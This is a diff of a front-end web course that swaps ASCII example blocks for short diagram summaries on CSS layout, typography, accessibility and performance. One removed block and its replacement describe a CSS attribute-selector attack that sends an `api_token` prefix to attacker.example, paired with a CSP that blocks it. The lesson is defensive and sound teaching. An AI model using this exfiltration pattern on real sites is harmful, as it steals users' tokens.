@@ -2057,17 +2057,7 @@ Visual hierarchy on the web comes from intentional contrast, layered surface col
    - When an outer card with `padding: 12px` wraps an inner thumbnail, giving both `border-radius: 16px` looks pinched and awkward. Use **concentric radii**: `R_outer = R_inner + padding` (e.g. `20px` outer, `8px` inner with `12px` padding).
    - Realistic elevation pairs a tight ambient contact shadow (`0 1px 2px rgb(0 0 0 / 0.25)`) with a soft diffused key-light shadow (`0 12px 28px -6px rgb(0 0 0 / 0.45)`) plus a `1px` top highlight border on dark surfaces.
 
-```text
-Example 1: Concentric Corner Radius Geometry
-
-+--------------------------------------+  <-- Outer card: border-radius = 20px, padding = 12px
-|   12px padding                       |
-|   +------------------------------+   |  <-- Inner media: border-radius = 20px - 12px = 8px
-|   |  Shared center of curvature! |   |
-|   +------------------------------+   |
-+--------------------------------------+
-Rule: inner-radius = max(0px, outer-radius - padding)
-```
+> **Diagram:** `concentric-radius` — Inner radius equals outer radius minus padding. Same radius 16px on both → uneven corner gap; outer 20px with 12px padding → inner 8px → both curves share one centre.
 
 > **Analogy** 💡
 >
@@ -2307,17 +2297,7 @@ Ninety percent of most web interfaces is text. Clean typography boils down to re
    - `overflow-wrap: break-word` breaks long URLs or hashes (`0x9f8c...`) only when a single token would otherwise overflow its container.
    - Single-line ellipsis requires three properties together: `white-space: nowrap; overflow: hidden; text-overflow: ellipsis;` (multi-line clamp uses `display: -webkit-box; -webkit-box-orient: vertical; -webkit-line-clamp: 2; overflow: hidden;`).
 
-```text
-Example 1: Why Fixed `line-height: 24px` Collides Multi-Line Headings
-
-A. Broken (`body { font-size: 16px; line-height: 24px }`):
-   Child <h1> has `font-size: 36px`, inherits fixed `24px` line box!
-   Line 1 (36px tall glyphs)  ==================
-   Line 2 (starts 24px down!) ==================  <-- 12px vertical glyph collision!
-
-B. Clean (`body { font-size: 16px; line-height: 1.5 }`):
-   Child <h1> inherits multiplier `1.5` -> 36px * 1.5 = 54px line box (tighten headings to 1.15 -> 41.4px).
-```
+> **Diagram:** `line-height-inherit` — A px line-height is inherited as px, a number as a factor. `body { line-height: 24px }` → the 36px `<h1>` gets 24px line boxes → lines overlap; `1.5` → 36 × 1.5 = 54px.
 
 > **Analogy** 📖
 >
@@ -3291,18 +3271,7 @@ The children get their area name once. Each breakpoint only redraws the map. A d
    - `@media (prefers-color-scheme: dark)`: follow OS light/dark theme preference.
    - `@media (prefers-reduced-motion: reduce)`: disable parallax, auto-playing spin loops, and large sweeping translations for users with vestibular disorders (replace large slides with gentle short opacity crossfades or instant state updates).
 
-```text
-Example 1: Fractional DPR Dead-Zone Bug vs Level 4 Range Syntax
-
-At 125% Windows display scaling, a window can measure `767.6px` CSS width:
-  Legacy pair:
-    @media (max-width: 767px) { ... }  --> FALSE (767.6 > 767)
-    @media (min-width: 768px) { ... }  --> FALSE (767.6 < 768)  ==> NEITHER MATCHES (broken layout!)
-
-  Modern range pair (48rem = 768px at 16px root):
-    @media (width < 48rem)    { ... }  --> TRUE  (767.6 < 768)
-    @media (width >= 48rem)   { ... }  --> FALSE                ==> EXACTLY ONE MATCHES ALWAYS!
-```
+> **Diagram:** `media-query-gap` — At 767.6px the old px pair matches neither query. 767.6px is above `max-width: 767px` and below `min-width: 768px`; `(width < 48rem)` matches it.
 
 > **Analogy** 🎚️
 >
@@ -3554,14 +3523,7 @@ Report 1: the page has no `<meta name="viewport" content="width=device-width, in
    - **Never write `transition: all 300ms ease`!** With `all`, every property that changes later is animated too: a class toggle or a media query that changes `width`, `padding` or `font-size` now runs layout on every frame. A transition starts only when a **computed value** changes. So `width: 50%` does not animate while you resize the window (its computed value stays `50%`), but `width: 50vw` does (it is computed to pixels). Always list exact properties: `transition: transform 180ms cubic-bezier(0.2, 0, 0, 1), background-color 150ms ease;`.
    - **Asymmetric Timing Feel:** Snappy UI enters/activates fast (`120–180ms ease-out`) so clicks feel responsive, and settles smoothly without sluggish linear easing.
 
-```text
-Example 1: Live DOM Scoping of CSS Custom Properties
-
-:root                           --accent: #0284c7  (sky blue)
-├── <button class="btn">        var(--accent)  ==> #0284c7
-└── <section class="callout-danger">  --accent: #f43f5e  (rose override on subtree!)
-    └── <button class="btn">    var(--accent)  ==> #f43f5e  (zero extra .btn-danger CSS needed!)
-```
+> **Diagram:** `custom-prop-scope` — `var(--accent)` takes the value from the nearest ancestor. `:root` `#0284c7` → root button is blue; `.callout-danger` sets `#f43f5e` → its button is rose.
 
 > **Analogy** 🔌
 >
@@ -3843,17 +3805,7 @@ Unlike strict XML parsers that halt with a fatal syntax screen on a single unclo
    - If stray text or a `<span>` is placed directly inside `<table>` outside `<tr>`/`<td>`, the **Foster Parenting** rule hoists that stray node *out above the entire `<table>`* in the DOM!
    - If inline tags mis-nest (`<b>Bold <i>Both</b> Italic</i>`), the **Adoption Agency Algorithm** clones `<i>` so the DOM remains a valid tree (`<b>Bold <i>Both</i></b><i> Italic</i>`).
 
-```text
-Example 1: What the HTML5 Tree Builder Actually Produces for `<p>Intro <div>Box</div></p>`
-
-Author wrote (invalid nesting):
-  <p>Intro <div>Box</div></p>
-
-Browser DOM actually constructed (3 sibling nodes — breaks `.prose p > *` & crashes SSR hydration!):
-  ├── <p>Intro </p>      <-- auto-closed when <div> start token arrived!
-  ├── <div>Box</div>     <-- inserted as SIBLING of <p>, not child!
-  └── <p></p>            <-- stray closing </p> triggers an empty phantom paragraph!
-```
+> **Diagram:** `p-div-autoclose` — A `<div>` inside `<p>` gives three sibling nodes. `<div>` closes the open `<p>` → `<p>Intro </p>`, `<div>Box</div>`, then the stray `</p>` makes an empty `<p></p>`.
 
 > **Analogy** 🛤️
 >
@@ -4115,19 +4067,7 @@ Alongside the visual Render Tree, every browser builds an **Accessibility Tree**
    - **Disclosure & Menus:** `aria-expanded="false" | "true"` + `aria-controls="panel-id"` announces open/closed toggle state; `aria-pressed="false" | "true"` marks stateful toggle buttons (Mute / Unmute); `aria-current="page"` marks the active link in navigation.
    - **Asynchronous Announcements (`aria-live`):** Screen readers do not automatically read DOM insertions outside focus unless inside a **pre-existing** live container! Use `role="status"` / `aria-live="polite"` for non-urgent toasts (*"3 results found"*, waits until current speech finishes) and `role="alert"` / `aria-live="assertive"` sparingly for urgent errors (*"Session expiring in 30s"*, interrupts speech immediately).
 
-```text
-Example 1: W3C Accessible Name Computation Precedence Ladder
-
-  1. aria-labelledby="hdr close-txt"   (HIGHEST — wins even over aria-label and visible text!)
-           |
-  2. aria-label="Close modal"          (Wins over visible inner text, e.g. overrides "×" glyph)
-           |
-  3. Native <label for> / alt="..."    (Standard visible HTML association)
-           |
-  4. Visible inner text (+ ::before)   (<button>Save Draft</button> -> "Save Draft")
-           |
-  5. title="..."                       (LOWEST last-resort fallback)
-```
+> **Diagram:** `accname-ladder` — The first source that exists gives the accessible name. `aria-labelledby="hdr action"` → "Billing Plan Close"; `aria-label`, the visible × and `title` are not used.
 
 > **Analogy** 🎙️
 >
@@ -4390,15 +4330,7 @@ Power users, motor-impaired users, switch-device operators, and screen-reader us
 3. **Modal Focus Lifecycle (Trap + Escape + Return to Opener):**
    - When a modal opens: remember `const opener = document.activeElement;`, move focus inside the modal, trap `Tab` / `Shift+Tab` (or mark background content `inert` — which `<dialog>.showModal()` does natively!), close on `Escape`, and **restore `opener.focus()`** when the modal closes so focus doesn't drop back to `<body>`!
 
-```text
-Example 1: Roving `tabindex` Inside a 4-Tab `role="tablist"`
-
-Initial state (Tab 1 active — pressing Tab once enters Tab 1; pressing Tab again jumps straight to Tabpanel!):
-  [ Overview (tabindex="0") ]  [ Metrics (tabindex="-1") ]  [ Logs (tabindex="-1") ]  [ Alerts (tabindex="-1") ]
-
-User presses ArrowRight once:
-  [ Overview (tabindex="-1") ] [ Metrics (tabindex="0", focused!) ] [ Logs (tabindex="-1") ] [ Alerts (tabindex="-1") ]
-```
+> **Diagram:** `roving-tabindex` — Roving tabindex: one Tab stop, arrows move inside it. Overview has `tabindex="0"` → ArrowRight → Metrics gets `0` and focus, Overview gets `-1` → the next Tab goes to the panel.
 
 > **Analogy** 🎛️
 >
@@ -5050,18 +4982,7 @@ Production forms demand precise field-level error summaries without clunky exter
    - **GET vs POST:** Never use `method="get"` for passwords, tokens, or state mutations — GET serializes values into the URL query string, so secrets end up in browser history, server access logs and shared links. GET must also be **safe** (it only reads): crawlers, link previews and prefetching send GET requests on their own, so a GET that deletes something will one day run without a user.
    - **`formnovalidate` on "Save Draft":** A secondary `<button type="submit" formnovalidate formaction="/drafts">Save Draft</button>` bypasses `required` validation cleanly while the primary Submit button still enforces full constraints.
 
-```text
-Example 1: Custom Accessible Validation Flow on Submit
-
-User clicks [Submit] on <form novalidate>
-  │
-  ├── form.checkValidity() === true  --> Disable submit button (`aria-disabled="true"`), send request
-  │
-  └── form.checkValidity() === false --> event.preventDefault()
-        1. Map each invalid field's `el.validity` flags -> human message in `#err-<id>`
-        2. Set `aria-invalid="true"` + `aria-describedby="err-<id>"`
-        3. Call `firstInvalidEl.focus()` so keyboard & screen-reader users land right on Error #1!
-```
+> **Diagram:** `submit-validation-flow` — Submit: `checkValidity()` picks one of two paths. Valid → `aria-disabled` on the button and send. Invalid → `preventDefault()` → message per field → `aria-invalid` → focus the first invalid field.
 
 > **Analogy** 🛂
 >
@@ -5408,17 +5329,7 @@ console.log(matchesPattern("[a-z0-9\\-]+", "My Project!"));  // false
    - Do not write `<svg hidden>`: the browser rule `[hidden] { display: none }` applies only to HTML elements, so the `<svg>` stays in the page and takes up space.
    - **Critical gotcha:** Inline SVG `<defs>` IDs (`<linearGradient id="glow">`, `<clipPath id="mask">`) share the **global HTML document ID namespace**! If Component A renders `<linearGradient id="grad">` and hides inside a `display: none` tab, Component B referencing `fill="url(#grad)"` goes **completely invisible/black** because `url(#grad)` resolves to the first hidden DOM node! Always prefix or scope SVG `<defs>` IDs uniquely per component/icon!
 
-```text
-Example 1: `viewBox="-50 -50 100 100"` Centered Coordinate Space Mapped Into a `200×200px` CSS Box
-
-  (-50, -50) top-left                         (50, -50) top-right
-       +-----------------------------------------+
-       |                    |                    |
-       |              (0, 0) center!             |  --> <circle cx="0" cy="0" r="40" pathLength="100" />
-       |                    |                    |      maps cleanly to (100px, 100px) with r = 80px!
-       +-----------------------------------------+
-  (-50,  50) bottom-left                      (50,  50) bottom-right
-```
+> **Diagram:** `viewbox-mapping` — `viewBox` maps its own units onto the CSS box. `-50 -50 100 100` in 200×200px → 1 unit = 2px → centre `(0,0)` at 100,100px → `r=40` is drawn as 80px.
 
 > **Analogy** 🎥
 >
@@ -5980,6 +5891,8 @@ The **`:has()` relational pseudo-class** is the biggest leap in CSS selector pow
    - **Screen-Reader Accessible `content` Syntax:** Generated text like `content: "↗";` IS read aloud by screen readers (*"up-right arrow"*!). Silence purely decorative glyph content with alternative-text slash syntax: **`content: "↗" / "";`** (with plain `content: "↗"` fallback above it if needed, or put decorative icons in `aria-hidden="true"` SVGs).
    - **`::marker`** styles list numbers and bullets (`color`, `font-variant-numeric`, `font-weight`) directly without stripping `list-style: none` (notice stripping `list-style: none` in Safari removes `role="list"` semantics unless `role="list"` is restored!).
 
+> **Diagram:** `has-direction` — `:has()` lets the condition look down or ahead. `.card:has(> img)` selects the parent card, not the image; `h2:has(+ p.lead)` selects the heading before the paragraph.
+
 ```text
 Example 1: Directional Combinators Unlocked by `:has()`
 
@@ -6531,6 +6444,8 @@ Modern CSS replaces brittle pixel widths and physical `left`/`right` directions 
      5. `top / right / bottom / left` → **`inset-block-start` / `inset-inline-end` / …** (shorthand: `inset-inline`, `inset-block`).
      6. `text-align: left | right` → **`text-align: start | end`**.
      7. `border-top-left-radius` → **`border-start-start-radius`**.
+
+> **Diagram:** `fit-content-bars` — `fit-content` follows the space, between two limits. Min 90px, max 420px: 600px space → 420px; 260px → 260px and wraps; 60px → 90px and overflows.
 
 ```text
 Example 1: `inline-size: fit-content` Across Three Container Widths
@@ -7713,15 +7628,7 @@ CSS `transform` applies a **4×4 homogeneous affine/projective matrix** to an el
    - Without `perspective: 900px` on the **parent scene** (telling the virtual camera how far `900px` away the viewer sits), `rotateY(45deg)` looks like a flat orthographic horizontal squash with zero foreshortening! Smaller perspective values (`300px`) create extreme wide-angle fish-eye distortion; `800px–1200px` looks natural.
    - By default, children inside a transformed parent flatten onto the parent's 2D plane (`transform-style: flat`). Building a two-sided 3D flipping flashcard requires **`transform-style: preserve-3d`** on the rotating card wrapper and **`backface-visibility: hidden`** on both front and back faces (with the back face pre-rotated `rotateY(180deg)`).
 
-```text
-Example 1: Why Transform Order Moves `(0, 0)` to Completely Different Screen Coordinates
-
-1. transform: translateX(100px) rotate(90deg)
-   Start (0,0) --[move +100 along X]--> (100, 0) --[spin 90deg in place]--> Final center = (100, 0)
-
-2. transform: rotate(90deg) translateX(100px)
-   Start (0,0) --[rotate local X axis 90deg down]--> local X now points +Y! --[move +100]--> Final center = (0, 100)!
-```
+> **Diagram:** `transform-order` — The same two transforms in a different order end apart. `translateX(100px) rotate(90deg)` → (100, 0); `rotate(90deg) translateX(100px)` → (0, 100).
 
 > **Analogy** 🧭
 >
@@ -8718,6 +8625,8 @@ Example 1: `box-shadow` vs `filter: drop-shadow()` vs `clip-path` Interaction
    (Why a wrapper? Because putting `filter` AND `clip-path` on the SAME node clips off its own drop-shadow!)
 ```
 
+> **Diagram:** `shadow-after-clip` — clip-path Cuts Off a Shadow Drawn on the Same Element. `box-shadow` draws the border box → filter plus `clip-path` on one element cuts the shadow off → `drop-shadow()` on a wrapper follows the clipped shape.
+
 > **Analogy** ✂️
 >
 > **Picture it — scissors (`clip-path`) vs airbrush stencil (`mask-image`)**
@@ -9230,16 +9139,7 @@ Every CSS architectural decision shows up directly in Google's three **Core Web 
    - **CLS (`impactFraction × distanceFraction`) Killers in HTML/CSS:** Images/ads/embeds without `width`/`height` or `aspect-ratio`, late-injected top promo banners pushing `<main>` down, and web-font swaps with mismatched metrics (tamed via **`size-adjust`** / **`ascent-override`** on fallback `@font-face`!).
    - **INP Killers in CSS:** Giant universal invalidations on click (toggling a class on `<body>` paired with complex `* .foo ~ .bar` selectors across a 15,000-node uncontained DOM!).
 
-```text
-Example 1: Why `@import` Inside CSS Delays LCP vs Parallel `<link>` Tags
-
-A. Sequential `@import` Waterfall (adds +1 full network RTT to First Paint & LCP!):
-   [HTML] --> [Download main.css] --> (Parse discovers @import!) --> [Download tokens.css] --> [First Paint]
-
-B. Parallel `<link rel="stylesheet">` in HTML `<head>` (Preload Scanner fires both at t = 0ms!):
-   [HTML] --> [Download tokens.css] ──┐
-          └-> [Download main.css  ] ──┴--> [First Paint 1 RTT earlier!]
-```
+> **Diagram:** `import-waterfall` — @import Makes the Second Stylesheet Wait for the First. With `@import`: HTML → main.css → tokens.css → first paint. With two `<link>` tags: HTML → both files at once → first paint, one round trip earlier.
 
 > **Analogy** 📚
 >
@@ -9525,19 +9425,7 @@ For twenty-five years, CSS forced designers into cylindrical sRGB **`hsl()`** �
 3. **`color-scheme: light dark` & `light-dark(lightVal, darkVal)`:**
    - Setting `color-scheme: light dark` on `:root` adapts native browser scrollbars, form controls, and system canvas colors automatically, and unlocks **`color: light-dark(#0f172a, #f8fafc)`** — resolving to the first color in light mode and the second color in dark mode (even inside a nested `[data-theme="light"] { color-scheme: light; }` subtree without writing `@media (prefers-color-scheme: dark)`!).
 
-```text
-Example 1: HSL `L = 50%` Contrast Failure vs OKLCH `L = 75%` Uniform Accessibility
-
-White text / dark #0f172a card with 3 status pills generated by rotating Hue ONLY:
-
-A. HSL (`hsl(H 100% 50%)`):
-   - Yellow (H=60):  luminance = 0.928 --> very bright on dark, unreadable with white text (1.07:1)
-   - Blue   (H=240): luminance = 0.072 --> unreadable on the dark card (2.08:1 FAIL)
-
-B. OKLCH (`oklch(0.76 0.14 H)`):
-   - Yellow/Amber (H=85), Emerald (H=155), Blue (H=250), Violet (H=305)
-   --> measured contrast on #0f172a: 8.81, 8.25, 8.25, 7.92 (all pass WCAG AA and AAA)
-```
+> **Diagram:** `hsl-vs-oklch-contrast` — Same HSL Lightness, Very Different Contrast; OKLCH Stays Even. On `#0f172a`: HSL yellow 16.6:1 and blue 2.08:1 → OKLCH 0.76 amber 8.81, emerald 8.25, blue 8.25, violet 7.92, all above 4.5:1.
 
 > **Analogy** 🎛️
 >
@@ -9772,6 +9660,8 @@ Static web typography required downloading four to eight separate files (`Regula
    - **`font-variant-numeric`:** `tabular-nums` (fixed-width digits for live tables/timers), `slashed-zero` (distinguishes `0` from `O` in hashes/IDs), `diagonal-fractions`.
    - **`unicode-range` Subsetting:** Split Latin (`U+0000-00FF`), Latin-Extended, and Cyrillic/CJK into separate `@font-face` blocks sharing one `font-family` name — browsers download **only** the character shard actually used on the current page, shrinking initial font payload from `180 KB` down to `22 KB`!
 
+> **Diagram:** `font-weight-range` — One Weight in @font-face Makes the Browser Fake Bold. `font-weight: 400` → `<strong>` gets faux bold. `font-weight: 100 900` → `<strong>` gets the real 700 design.
+
 ```text
 Example 1: Utopia Fluid Modular Type Scale (Tighter Ratio on Mobile, Wider Contrast on Desktop)
 
@@ -9782,6 +9672,8 @@ Desktop @ 1280px (base = 1.125rem, Perfect-Fourth ratio = 1.333x -> dramatic edi
   Step 0 (body): 1.125rem | Step 1 (h3): 1.500rem | Step 2 (h2): 1.999rem | Step 3 (h1): 2.665rem
 (Each step connects smoothly via one `--step-N: clamp(minRem, slopeVw + interceptRem, maxRem)` token!)
 ```
+
+> **Diagram:** `fluid-type-clamp` — clamp() Grows the h1 Smoothly Between Two Screen Widths. `--step-3` stays 1.728rem up to 360px → grows with a rem + vw slope → stops at 2.665rem from 1280px.
 
 > **Analogy** 🎻
 >
@@ -10578,6 +10470,8 @@ Example 1: What Survives vs Disappears Under `@media (forced-colors: active)`
   4. background: #1e293b; border: 1px solid transparent;              CRISP 1px HIGH-CONTRAST CARD BORDER!
 ```
 
+> **Diagram:** `forced-colors-survival` — Forced Colors Removes box-shadow; Outlines and Borders Stay. `outline: none` + `box-shadow` → shadow stripped, no focus ring. `outline: 2px solid transparent` → the system colors the ring.
+
 > **Analogy** 🔦
 >
 > **Picture it — night-vision thermal goggles (`forced-colors`)**
@@ -10605,6 +10499,8 @@ console.log(survivesForcedColors({ outlineStyle: "solid", borderWidthPx: 1, boxS
 > **Warning**
 >
 > Always test **Cmd/Ctrl + P (Print Preview)** on dashboard shells! Fixed `100dvh` + `overflow-y: auto` wrappers are the #1 reason enterprise invoice and report pages print only the first viewport screen and truncate the rest of the document.
+
+> **Diagram:** `print-scroll-clip` — A Screen-High Scroll Box Prints Only What Is in View. `100dvh` scroll box → only rows 1-20 print. `height: auto` in `@media print` → rows 1-60 flow onto 3 pages.
 
 #### Page Numbers and Headers With Page-Margin Boxes
 
@@ -10885,21 +10781,7 @@ Even with zero JavaScript execution allowed, raw HTML attributes and attacker-co
    - In the 2000s, malicious sites rendered 10,000 hidden bank/health links with `a:visited { background-image: url(...); width: 200px; }` and read `offsetWidth` or `getComputedStyle(a).color` in 5 milliseconds to steal a visitor's entire browsing history!
    - Modern browsers enforce **`:visited` Privacy Isolation** (Chrome 136+ also colors a link as visited only if you followed it from this same site before): `a:visited` can **only** modify solid color properties (`color`, `background-color`, `border-color`, `outline-color`, SVG `fill`/`stroke` — zero `background-image`, zero `opacity`, zero box dimensions!), and **`getComputedStyle(link).color` ALWAYS lies and returns the unvisited `:link` color** to JavaScript!
 
-```text
-Example 1: CSS Attribute-Selector Secret Exfiltration & Why CSP Stops It
-
-Page DOM:  <input name="api_token" value="a9f3...">
-
-Injected Untrusted CSS:
-  input[name="api_token"][value^="a9f3"] {
-      background: url("https://attacker.example/steal?prefix=a9f3");
-  }
-
-How Strict CSP Defeats Both Stages:
-  Content-Security-Policy: default-src 'self'; style-src 'self' 'nonce-r4nd0m'; img-src 'self' data:; frame-ancestors 'none';
-  --> Stage 1 blocked: injected <style> lacks server nonce -> rejected before CSSOM parse!
-  --> Stage 2 blocked: even if CSS parsed, img-src 'self' blocks outbound request to attacker.example!
-```
+> **Diagram:** `css-exfiltration` — Injected CSS Can Leak a Token Without Any JavaScript. `input value="a9f3..."` → injected `[value^="a9f3"]` rule → request to attacker.example. CSP: style without nonce refused → image request blocked.
 
 > **Analogy** 🕵️
 >
@@ -11190,17 +11072,7 @@ Guessing by randomly tossing `display: flex`, `width: 100%`, and `z-index: 999` 
 5. **Workflow 5 — Paint Flashing, Layout Shift Regions & Layers 3D View:**
    - In **Rendering**, enable **Paint flashing** (green rectangles highlight main-thread repaints — a compositor `transform` animation shows **zero green flashes**, whereas `left`/`background-position` flashes bright green every frame!) and **Layout Shift Regions** (blue flashes pinpoint exact CLS culprits on load!).
 
-```text
-Example 1: 60-Second DevTools Root-Cause Triage Tree
-
-Symptom                                      Exact DevTools Tool (0 Guessing!)
----------------------------------------------------------------------------------------------------
-1. "My CSS rule isn't applying!"         --> Computed tab -> expand property -> check @layer / specificity / ⓘ badge
-2. "Mystery horizontal page scrollbar!"  --> Console `getBoundingClientRect().right > clientWidth` scan
-3. "Tooltip vanishes when I move mouse!" --> Styles `:hov` -> pin `:hover` + `:focus-within` (or F8 pause in Sources)
-4. "Grid columns aren't equal width!"    --> Click `[grid]` badge -> Layout pane -> Show track sizes (`1fr` vs `minmax(0,1fr)`)
-5. "Animation drops below 60fps!"        --> Rendering -> Paint flashing (green = repaint) + Performance -> Forced reflow
-```
+> **Diagram:** `devtools-triage` — Start From the Symptom and Open the One Tool That Answers It. Rule not applied → Computed tab. Sideways scroll → Console rect scan. Tooltip disappears → `:hov`. Uneven columns → `[grid]` badge. Stutter → Paint flashing.
 
 > **Analogy** 🩺
 >
@@ -11447,6 +11319,8 @@ RIGHT (95% opaque legible base -> lowers alpha to 68% ONLY when `backdrop-filter
       .nav { background: rgb(17 21 26 / 0.68); backdrop-filter: blur(12px); }
   }
 ```
+
+> **Diagram:** `supports-coupled-fallback` — Lower the Alpha Only When the Blur Really Works. Base alpha 0.95 → `@supports` blur? yes: alpha 0.68 + blur, no: stays 0.95. Alpha 0.4 without the gate is unreadable.
 
 > **Analogy** 🧗
 >
@@ -11752,18 +11626,7 @@ Mockups in Figma always contain tidy 3-word English titles, perfectly proportion
    7. **Accidental Image-Overlay Ghost Dragging / Blocking Clicks → Add `pointer-events: none; user-select: none;`** on purely decorative gradient scrims (`::after`) so users can still click buttons and select text underneath!
    8. **`!important` & Magic `z-index: 999999` Wars → Replace with `@layer` architecture, named `--z-dropdown: 20; --z-sticky: 40; --z-toast: 60;` scale tokens, `isolation: isolate`, and Top-Layer `<dialog>` / `[popover]`.**
 
-```text
-Example 1: What Happens to Un-Defensive vs Defensive Card Header Under German i18n + Long Token
-
-English Mockup:   [ Billing ]                                      [ Edit ]
-German + Token:   [ Abrechnungseinstellungen (org_9f8a7b6c5d...) ] [ Bearbeiten ]
-
-A. Un-defensive (`display: flex; justify-content: space-between; height: 48px`):
-   "Abrechnungseinstellungen..." slams straight into "Bearbeiten" with 0px gap, overflows 48px height, and blows past card right border!
-
-B. Defensive (`display: flex; flex-wrap: wrap; justify-content: space-between; gap: 0.75rem 1rem; min-block-size: 48px`):
-   Maintains >= 16px horizontal gap, wraps cleanly onto row 2 if needed, and expands height gracefully!
-```
+> **Diagram:** `defensive-card-header` — German Text Breaks a Fixed Header; a Defensive One Wraps. `height: 48px`, no gap → German title runs into the button. `flex-wrap` + `gap` + `min-block-size` → the button moves to row 2.
 
 > **Analogy** 🛟
 >
@@ -12015,19 +11878,7 @@ How do all forty-four topics fit together inside **one real production system**?
    - **Outer Page Shell (`@media (width >= 56rem)`):** Mobile single-column stack upgrading to `grid-template-columns: 240px minmax(0, 1fr)` (`minmax(0, 1fr)` prevents `<pre>` and wide tables from blowing out `<main>`!).
    - **Inner Metric Cards (`repeat(auto-fit, minmax(min(100%, 16rem), 1fr))` + `subgrid` + `@container`):** Every card slot declares `container: card / inline-size` while inner cards align headers, bodies, and footers across rows via `subgrid`, rendering `border: 1px solid transparent` and `outline: 2px solid transparent` on focus so Windows High Contrast Mode works out of the box!
 
-```text
-Example 1: Complete Production App-Shell Responsibility Stack
-
-  [1. HTML Spine]     Skip-link -> <header> + <nav> + <main id="main"> + <dialog> + [popover] + role="status"
-         │
-  [2. @layer Stack]   reset -> tokens (oklch + light-dark) -> base -> vendor -> components -> utilities
-         │
-  [3. Outer Shell]    CSS Grid (`240px minmax(0, 1fr)` @ >= 56rem) + `min-block-size: 100dvh` + `overflow-x: clip`
-         │
-  [4. Inner Cards]    `auto-fit` `minmax(min(100%, 16rem), 1fr)` + `container-type: inline-size` + `subgrid`
-         │
-  [5. Motion & Perf]  `transform`/`opacity` + `prefers-reduced-motion` + below-fold `content-visibility: auto`
-```
+> **Diagram:** `app-shell-stack` — Each Layer of the App Shell Has One Job. HTML spine → `@layer` stack → outer grid shell → inner cards → motion and speed.
 
 > **Analogy** 🏛️
 >
